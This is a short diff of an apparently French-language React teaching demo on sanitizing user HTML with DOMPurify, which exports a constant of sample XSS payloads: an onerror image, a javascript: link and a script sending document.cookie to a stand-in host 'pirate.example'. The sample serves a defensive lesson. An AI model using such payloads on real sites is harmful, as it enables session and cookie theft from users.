@@ -4,7 +4,7 @@ import { useState } from 'react'
 export const titre = 'D54 · DOMPurify : avant / après'
 export const objectif = 'Savoir que tout HTML saisi par des humains passe par DOMPurify.sanitize avant d’entrer dans le DOM par dangerouslySetInnerHTML.'
 
-const PIEGE = '<p>Option <strong>SLAM</strong></p>\n<img src="x" onerror="alert(\'xss\')">\n<a href="javascript:alert(1)">brochure</a>\n<script>fetch("https://pirate.example/?c=" + document.cookie)</script>'
+export const PIEGE = '<p>Option <strong>SLAM</strong></p>\n<img src="x" onerror="alert(\'xss\')">\n<a href="javascript:alert(1)">brochure</a>\n<script>fetch("https://pirate.example/?c=" + document.cookie)</script>'
 
 export default function DemoDomPurify() {
   const [html, setHtml] = useState(PIEGE)
